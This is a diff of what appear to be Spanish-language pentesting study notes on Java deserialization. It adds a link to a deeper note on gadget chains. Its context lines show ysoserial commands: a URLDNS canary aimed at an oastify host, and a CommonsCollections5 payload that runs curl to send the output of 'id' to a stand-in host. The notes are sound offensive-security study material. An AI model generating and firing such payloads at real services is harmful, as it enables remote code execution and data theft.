@@ -62,7 +62,7 @@ $ java -jar ysoserial.jar URLDNS "http://x.oastify.com"   # canario ciego
 $ java -jar ysoserial.jar CommonsCollections5 'curl http://x/`id`' | base64
 ```
 
-<mark style="background: #8000E1A6;">El flujo Java es: `URLDNS` para confirmar que el `readObject` es alcanzable, GadgetProbe para ver qué bibliotecas hay, y entonces la cadena concreta de `ysoserial` que esas bibliotecas permiten</mark>. Sin ese reconocimiento previo se dispara a ciegas.
+<mark style="background: #8000E1A6;">El flujo Java es: `URLDNS` para confirmar que el `readObject` es alcanzable, GadgetProbe para ver qué bibliotecas hay, y entonces la cadena concreta de `ysoserial` que esas bibliotecas permiten</mark>. Sin ese reconocimiento previo se dispara a ciegas. El detalle por dentro de cada cadena (Commons-Collections paso a paso, `TemplatesImpl`, JNDI) está en [[07 - ysoserial y GadgetProbe por dentro|Deserialización avanzada (38)]].
 
 # .NET
 
